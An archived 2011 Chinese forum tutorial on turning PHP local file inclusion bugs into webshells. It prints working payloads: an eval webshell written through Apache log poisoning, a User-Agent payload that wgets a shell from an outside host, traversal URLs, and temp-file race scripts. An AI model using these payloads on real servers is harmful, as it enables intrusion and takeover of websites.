@@ -1,0 +1,229 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>PHP安全之LFI漏洞GetShell方法大阅兵</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>PHP安全之LFI漏洞GetShell方法大阅兵</h1>
+
+<div class="meta">
+
+作者：LengF
+
+<br>
+
+发布时间：2011-06-16 23:23:40
+
+<br>
+
+浏览：5880
+
+&nbsp;&nbsp;
+
+评论：19
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">PHP安全之LFI漏洞GetShell方法大阅兵</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2011-06-16 23:23:40</span>
+<span class="meta_comments"><a href="articles-16221.html#comments">19</a></span>
+                        <span class="meta_author"><a href="members-profile-5451.html" title="LengF" rel="author" class="article-meta-data"><i class="fa fa-user"></i>LengF</a></span>
+                        <span class="meta_eyes">5880</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+Author:LengF&nbsp; &nbsp;Blog:<a href="https://www.t00ls.com/" target="_blank">www.81sec.com</a>&nbsp; &nbsp;&nbsp;&nbsp;<br>
+<strong>0x00 题外话</strong><br>
+关于PHP中LFI(Local File Include,本地文件包含)漏洞很多朋友都不是很熟悉，其实网络上有很多这方面的资料，特别说国外的paper。虽然很多资料讲得不是很详细，但是大家都懒得去测试，本文就给大家总结下，并讲述完整的利用方法。[separator]<br>
+<strong>0x01 LFI的GETSHELL思路</strong><br>
+在讲述如何利用LFI来或者webshell之前，不得不提醒大家php5.3.4中截断的bug已经修复了，所以在一些情况下不能成功利用也不要奇怪。<br>
+1.包含上传文件<br>
+只要目标服务器支持上传，不管是jpg，txt，gif等都可以，在其中包含一句话木马即可，这种方法很简单没什么可说的。<br>
+2.包含data:// 或者php://input 伪协议<br>
+利用该方法的前提是php.ini中allow_url_include=On，另外必须支持php://filter伪协议<br>
+我们来尝试这样一种情况，假设有文件包含漏洞代码如下：<div id="code0"><pre><code>&lt;?php<br>
+$query=$_GET[‘p’];<br>
+Include($query);<br>
+?&gt;</code></pre></div>在allow_url_include=On就是远程文件包含了，假设这里为off，那就只能本地包含了。那么我们如何利用，我们就来谈谈利用PHP Input/Ouput Wrapper获取webshell了。我给大家写了一个利用程序，如图01：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1106/110616232447a65a6364d788f4.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1106/110616232447a65a6364d788f4.jpg" class="size-full visible animated" width="480px"></a></div><br>
+这个漏洞的利用就到此了。这个漏洞对于php5.0以下有效，5.3测试失败，其他大家自行总结。还是比较鸡肋，不过不亏为一种好思路。<br>
+3.日志包含log日志文件<br>
+日志包含，这个还是比较实用的，一般apache或者其他的日志都会比较大，而我们为什么能通过日志getwebshell？比如apache，当我们访问一个网站的网页时，页面出错，服务器会记录访问的连接地址，如果我们带入恶意的代码那么这个就会被包含在日志文件中。所以我们一般的利用步骤是：<br>
+首先访问一个不可能存在页面并且携带恶意代码，比如邪恶代码为：<div id="code1"><pre><code>&lt;?php fputs(fopen("/www/shell.php","W+"),"&lt;?php eval($_POST[a]?&gt;";?&gt;</code></pre></div>将它转换为url编码，然后访问<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.81sec.com%2F%2Burlencode" target="_blank">http://www.81sec.com/+urlencode</a>(邪恶代码)<br>
+这个页面肯定不存在，那么在错误日志中就会形成一条这样日志，接下来，我们就包含这条日志：<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.81sec.com%2Ftest.php%3Fp%3D..%2F..%2F..%2F..%2Fvar%2Flogs%2Fapache%2Fwww_error.log" target="_blank">http://www.81sec.com/test.php?p=../../../../var/logs/apache/www_error.log</a><br>
+apache路径需要自己去猜解，我这里只是给个实例，访问后就会生成一个shell了。<br>
+4.包含/proc/self/environ环境变量<br>
+这个是利用Linux中的环境变量作为基础，很多时候这个方法行不通，因为没有/proc/self/environ的访问权限.同读取/etc/passwd一样，如果你访问/proc/self/environ有如图02：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1106/1106162324c0db50f521b1c373.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1106/1106162324c0db50f521b1c373.jpg" class="size-full visible animated" width="480px"></a></div><br>
+看到这个代码就知道为什么利用这个Linux的环境变量，这里会有用户访问web的session信息，其中也会包含user-agent的参数，这个参数你浏览器名称的参数。而这个参数在我们客户端是可以修改的。<br>
+对于上面的LFI代码，我们可以这样利用：<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.81sec.com%2Ftest.php%3Fp%3D..%2F..%2F..%2F..%2Fproc%2Fself%2Fenviron" target="_blank">http://www.81sec.com/test.php?p=../../../../proc/self/environ</a><br>
+如果能得到上图类似的内容说明有权限，就可以利用下面的方法得到webshell，我将两种方法。<br>
+方法一：借助firefox的插件user agent switch<br>
+利用方法很简单也很方便。我们先构造好自己的邪恶代码：<div id="code2"><pre><code>&lt;?system('wget http://81sec.com/shell.txt -O shell.php');?&gt;</code></pre></div>然后通过这个插件修改user-agent，如图03：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1106/1106162324dd065f425dbe9db2.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1106/1106162324dd065f425dbe9db2.jpg" class="size-full visible animated" width="480px"></a></div><br>
+先选择上图的Edit User Agents 然后按照你如图04设置：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1106/11061623243a186f7fe998465d.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1106/11061623243a186f7fe998465d.jpg" class="size-full visible animated" width="480px"></a></div><br>
+完成后，访问/proc/self/environ即可。就可以得到shell了。这种方法从个人实践上来说相当的鸡肋。<br>
+方法二：自己用php写一个socket程序，发送http数据的时候记得修改user-agent选项为你的代码即可，具体的代码和上面第2种方法类似，留给大家去发挥了。<br>
+5.包含session文件<br>
+这个方法来自于k4shifz博客<br>
+php保存格式 sess_SESSIONID&nbsp;&nbsp;默认位置是/tmp/和c:/windows/temp/ 。<br>
+关于最后一种比较麻烦，也够鸡肋。大家不要想当然，认为tmp和move_uploaded_file()有关，其实没有move_uploaded_file()函数时，php会自动、马上清除tmp文件，而让它保留在服务器的方法是 慢连接 。测试包含temp文件所用两脚本，这个方法唯一好处就是向任意php文件发包，php总会先在服务器上生成tmp文件，然后慢连接使它不被删除<br>
+(前提是php.ini file_uploads = On，5.3.1中增加了max_file_uploads，默认最大一次上传20个)：<div id="code3"><pre><code>&lt;?<br>
+/* 这个所用时间较少 ， 会产生20个临时文件 */<br>
+set_time_limit(0);<br>
+$cmd = 'Content-Disposition: form-data; name="evil"; filename="evil.php"<br>
+Content-Type: zzz<br>
+&lt;?phpinfo()?&gt;<br>
+--k4shifz_boundary<br>
+';<br>
+$fs=fsockopen('localhost',80);<br>
+/* you can also use HTTP/1.1 */<br>
+fputs($fs,'POST /test.php HTTP/1.0<br>
+Content-Type: multipart/form-data; boundary=k4shifz_boundary<br>
+Host: localhost<br>
+Content-Length: 999999<br>
+--k4shifz_boundary<br>
+'.$cmd);<br>
+while($fs)<br>
+{<br>
+ fputs($fs,$cmd);<br>
+ sleep(1);<br>
+}<br>
+fclose($fs);<br>
+exit;<br>
+?&gt;<br>
+&lt;?<br>
+/* 所用时间较长，会产生1个临时文件 */<br>
+set_time_limit(0);<br>
+$fs=fsockopen('localhost',80);<br>
+fputs($fs,'POST /test.php HTTP/1.0<br>
+Content-Type: multipart/form-data; boundary=k4shifz_boundary<br>
+Host: localhost<br>
+Content-Length: 999999<br>
+--k4shifz_boundary<br>
+Content-Disposition: form-data; name="evil"; filename="evil.php"<br>
+Content-Type: zzz<br>
+&lt;?phpinfo()?&gt;<br>
+--k4shifz_boundary--<br>
+');<br>
+while($fs)<br>
+{<br>
+ fputs($fs,'AAAA');<br>
+ sleep(1);<br>
+}<br>
+fclose($fs);<br>
+exit;<br>
+?&gt;</code></pre></div>我没有实战测试过，不敢胡说，大家自己测试吧。<br>
+6.包含其他由php程序创建的文件<br>
+这个方法一般是依赖于你对程序的了解，适用于白盒测试漏洞挖掘的时候利用。当你发现一个LFI，那么你就必须详细阅读这个程序的其他文件，有可能存在变量覆盖漏洞，可以利用变量覆盖漏洞来执行某些php代码。给大家一个例子，关于bo-blog的变量覆盖漏洞利用的两个。<br>
+<br>
+最后扯淡下，大牛就绕过了，本文只是扫盲，实际应用过程中会有不同的情况，需要自己随机应变。<br>
+[参考文档]<br>
+[+]http://gynvael.coldwind.pl/download.php?f=PHP_LFI_rfc1867_temporary_files.pdf<br>
+[+]http://hi.baidu.com/kashifs/blog/item/7a4bbcff72cea90308244d2b.html</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/54/51_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5451.html"><span>LengF</span></a><span class="posts">18篇文章</span><span class="posts">157篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">Http://blog.sec-lab.org<br>
+http://www.bhst.org</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
